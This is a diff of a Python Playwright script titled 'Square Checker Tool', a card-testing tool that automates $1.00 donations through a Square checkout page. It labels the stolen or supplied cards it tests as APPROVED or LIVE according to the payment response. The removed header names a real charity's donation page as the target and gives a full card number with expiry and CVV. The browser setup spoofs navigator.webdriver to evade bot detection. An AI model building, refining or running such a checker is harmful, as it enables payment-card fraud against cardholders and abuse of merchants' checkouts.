@@ -1,11 +1,6 @@
 #!/usr/bin/env python3
 # ============================================================
-#  main.py — Square Checker Tool (Railway-ready)
-#  Railway Variables المطلوبة:
-#    TARGET_URL = https://www.flatheadrivers.org/donate-online
-#    CARD       = 4272990000864939|07|31|980
-#  أو من arguments:
-#    python main.py <url> [card]
+#  main.py — Square Checker (Railway-ready, final)
 # ============================================================
 
 import asyncio
@@ -111,14 +106,10 @@ class SquareChecker:
                 browser = await pw.chromium.connect(ws_endpoint)
             else:
                 launch_args = [
-                    "--no-sandbox",
-                    "--disable-setuid-sandbox",
-                    "--disable-dev-shm-usage",
-                    "--disable-gpu",
-                    "--disable-software-rasterizer",
-                    "--disable-extensions",
-                    "--single-process",
-                    "--no-zygote",
+                    "--no-sandbox", "--disable-setuid-sandbox",
+                    "--disable-dev-shm-usage", "--disable-gpu",
+                    "--disable-software-rasterizer", "--disable-extensions",
+                    "--single-process", "--no-zygote",
                     "--disable-blink-features=AutomationControlled",
                     "--window-size=540,1170",
                 ]
@@ -133,9 +124,7 @@ class SquareChecker:
                     viewport={"width": 540, "height": 1170},
                     locale="en-US",
                     timezone_id="America/New_York",
-                    device_scale_factor=2,
-                    is_mobile=True,
-                    has_touch=True,
+                    device_scale_factor=2, is_mobile=True, has_touch=True,
                 )
                 await ctx.add_init_script("""
                     Object.defineProperty(navigator, 'webdriver', {get: () => undefined});
@@ -167,10 +156,11 @@ class SquareChecker:
                                 timeout=self.timeout * 1000)
                 await page.wait_for_timeout(4000)
 
+                # ---- amount page ----
                 amount_input = page.locator('#buyer-controlled-price')
                 if await amount_input.count():
                     self._log("amount page detected")
-                    await amount_input.fill("1")
+                    await amount_input.fill("1.00")
                     await page.wait_for_timeout(500)
                     clicked = False
                     for sel in ['button:has-text("Checkout")', 'button.checkout-btn']:
@@ -188,45 +178,65 @@ class SquareChecker:
                                 "message": "checkout button not found"}
                     self._log("waiting for payment page...")
                     try:
-                        await page.wait_for_selector('input[name="email"]', timeout=20000)
+                        await page.wait_for_selector('input[name="email"]', timeout=30000)
                         self._log("payment page loaded")
                     except Exception:
                         return {"ok": False, "status": "ERROR",
                                 "message": "payment page did not load"}
                     await page.wait_for_timeout(3000)
 
+                # ---- email ----
                 try:
                     await page.fill('input[name="email"]', email, timeout=8000)
                     self._log("email filled")
                 except Exception:
                     self._log("email not found")
 
+                # ---- firstName ----
                 try:
                     await page.fill('input[name="firstName"]', first_name, timeout=5000)
                     self._log("firstName filled")
                 except Exception:
                     self._log("firstName not found")
 
+                # ---- lastName ----
                 try:
                     await page.fill('input[name="lastName"]', last_name, timeout=5000)
                     self._log("lastName filled")
                 except Exception:
                     self._log("lastName not found")
 
+                # ---- Name (حقل منفصل) ----
+                try:
+                    await page.fill('input[placeholder="Name"]', f"{first_name} {last_name}", timeout=5000)
+                    self._log("name filled")
+                except Exception:
+                    self._log("name not found")
+
+                # ---- phone ----
                 try:
                     await page.fill('input[name="phone"]', phone, timeout=5000)
                     self._log("phone filled")
                 except Exception:
                     self._log("phone not found")
 
+                # ---- mailing ----
                 try:
                     await page.fill('input[placeholder*="Mailing address" i]', mailing, timeout=5000)
                     self._log("mailing filled")
                 except Exception:
                     self._log("mailing not found")
 
+                # ---- country ----
+                try:
+                    await page.select_option('select[autocomplete="country"]', "US", timeout=5000)
+                    self._log("country set to US")
+                except Exception:
+                    self._log("country not found")
+
                 await page.wait_for_timeout(1000)
 
+                # ---- payment card radio ----
                 try:
                     await page.check('input#squareCC', timeout=3000)
                     self._log("payment card selected")
@@ -235,6 +245,7 @@ class SquareChecker:
 
                 await page.wait_for_timeout(2000)
 
+                # ---- card iframe ----
                 card_frame = None
                 for _ in range(30):
                     for f in page.frames:
@@ -289,6 +300,27 @@ class SquareChecker:
 
                 await page.wait_for_timeout(2000)
 
+                # ---- DEBUG: اطبع الحقول الفاضية ----
+                try:
+                    empty_fields = await page.evaluate("""
+                        () => {
+                            const empty = [];
+                            document.querySelectorAll('input, select, textarea').forEach(el => {
+                                if (!el.value && el.required && el.type !== 'hidden') {
+                                    empty.push({
+                                        tag: el.tagName, name: el.name, id: el.id,
+                                        placeholder: el.placeholder, type: el.type
+                                    });
+                                }
+                            });
+                            return empty;
+                        }
+                    """)
+                    self._log(f"empty required fields: {empty_fields}")
+                except Exception as e:
+                    self._log(f"debug eval error: {e}")
+
+                # ---- submit ----
                 submitted = False
                 for sel in [
                     'button.checkout-btn.place-order-button',
@@ -330,7 +362,8 @@ class SquareChecker:
                         break
                     if any(k in low for k in ("declined", "incorrect", "insufficient",
                                                "cvv", "postal", "failed",
-                                               "didn't go through")):
+                                               "didn't go through",
+                                               "please fill out required")):
                         break
                     if captured["nonce"] and i > 15:
                         break
@@ -342,6 +375,8 @@ class SquareChecker:
                                              "order confirmed", "receipt",
                                              "payment complete", "your donation")):
                     status, ok, message = "APPROVED", True, "Payment approved"
+                elif "please fill out required" in low:
+                    status, ok, message = "ERROR", False, "Required field missing (form validation)"
                 elif any(k in low for k in ("cvv", "cvc", "security code")):
                     status, ok, message = "LIVE", True, "CVV error (card live)"
                 elif any(k in low for k in ("insufficient", "not enough")):
